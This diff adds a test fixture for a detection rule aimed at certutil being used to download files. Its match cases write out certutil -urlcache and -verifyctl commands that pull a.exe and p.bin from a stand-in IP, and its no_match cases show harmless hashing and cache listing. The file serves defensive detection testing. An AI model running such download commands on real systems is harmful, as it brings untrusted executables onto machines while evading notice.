@@ -1,0 +1,19 @@
+rule: 7f0c2a10-5b1e-4c55-9e0a-1a2b3c4d5e02
+match:
+  - name: urlcache download
+    event:
+      Image: 'C:\Windows\System32\certutil.exe'
+      CommandLine: 'certutil.exe -urlcache -split -f http://203.0.113.9/a.exe C:\Users\Public\a.exe'
+  - name: verifyctl download
+    event:
+      Image: 'C:\Windows\System32\CertUtil.exe'
+      CommandLine: 'certutil -verifyctl -split -f https://203.0.113.9/p.bin'
+no_match:
+  - name: hash a local file
+    event:
+      Image: 'C:\Windows\System32\certutil.exe'
+      CommandLine: 'certutil -hashfile C:\tools\setup.msi SHA256'
+  - name: urlcache listing without a URL
+    event:
+      Image: 'C:\Windows\System32\certutil.exe'
+      CommandLine: 'certutil -urlcache *'
